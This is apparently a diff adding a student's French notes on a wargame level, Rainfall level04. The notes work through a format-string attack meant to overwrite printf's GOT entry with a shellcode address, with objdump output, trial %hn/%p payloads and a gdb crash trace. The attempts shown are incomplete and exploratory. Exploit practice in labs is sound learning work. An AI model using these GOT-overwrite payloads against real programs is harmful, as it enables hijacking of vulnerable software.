@@ -1,0 +1,51 @@
+Il faut trouvé l'addresse d'une fonction de la libc dans la GOT (voir comment faire)
+Je ne comprends pas encore parfaitement comment la mecanique de récriture marche
+C'est les addresse que je passes dans la string qui vont etre ecrasé par les %hn je supposes
+Comme dans ex 00 on utilise ce que j'ai codé
+
+level04@rainfall:~$ objdump -R riviera
+
+riviera:     file format elf64-x86-64
+
+DYNAMIC RELOCATION RECORDS
+OFFSET           TYPE              VALUE
+0000000000403fd8 R_X86_64_GLOB_DAT  __libc_start_main@GLIBC_2.34
+0000000000403fe0 R_X86_64_GLOB_DAT  __gmon_start__@Base
+0000000000404060 R_X86_64_COPY     stdout@GLIBC_2.2.5
+0000000000404070 R_X86_64_COPY     stdin@GLIBC_2.2.5
+0000000000404000 R_X86_64_JUMP_SLOT  strncpy@GLIBC_2.2.5
+0000000000404008 R_X86_64_JUMP_SLOT  puts@GLIBC_2.2.5
+0000000000404010 R_X86_64_JUMP_SLOT  printf@GLIBC_2.2.5
+0000000000404018 R_X86_64_JUMP_SLOT  memset@GLIBC_2.2.5
+0000000000404020 R_X86_64_JUMP_SLOT  strcspn@GLIBC_2.2.5
+0000000000404028 R_X86_64_JUMP_SLOT  fgets@GLIBC_2.2.5
+0000000000404030 R_X86_64_JUMP_SLOT  fflush@GLIBC_2.2.5
+
+On va tenter d'utiliser printf
+
+0000000000404010 : printf in got
+
+on découpe l'addresse du shellcode (0x7fffffffe58a)
+
+1/ 0xe58a => 58762 / 58730
+2/ 0xffff => 65535
+3/ 0x7fff => 32767
+4/ 0x0000 => ?
+input : 
+\x4010\x0040\x0000\x0000%58730x%7$hn%65535x%8$hn%32767%9$hn
+\x4010\x0040\x0000\x0000%58730x%1hn%65535x%2hn%32767%3hn
+
+\x4010\x0040\x0000\x0000%18$p
+
+\x4010\x0040\x0000%58730x%7$hn
+
+AAAA.%1$p.%2$p%3$p%58730x%1$hn  
+
+AAAA.%1$p.%2$p.%3$p.%4$p.%5$p
+%10$p.AAAAAAAAAAAAAAAAAAAAAAAAAaa
+
+Program received signal SIGSEGV, Segmentation fault.
+printf_positional (buf=buf@entry=0x7fffffffde50, format=format@entry=0x404088 <log_buf+8> "%16x%10$hn", readonly_format=readonly_format@entry=0, ap=ap@entry=0x7fffffffdf50, 
+    ap_savep=ap_savep@entry=0x7fffffffd9c8, nspecs_done=nspecs_done@entry=1, lead_str_end=<optimized out>, work_buffer=<optimized out>, save_errno=<optimized out>, grouping=<optimized out>, 
+    thousands_sep=<optimized out>, mode_flags=<optimized out>) at ./stdio-common/vfprintf-process-arg.c:350
+warning: 350	./stdio-common/vfprintf-process-arg.c: No such file or directory
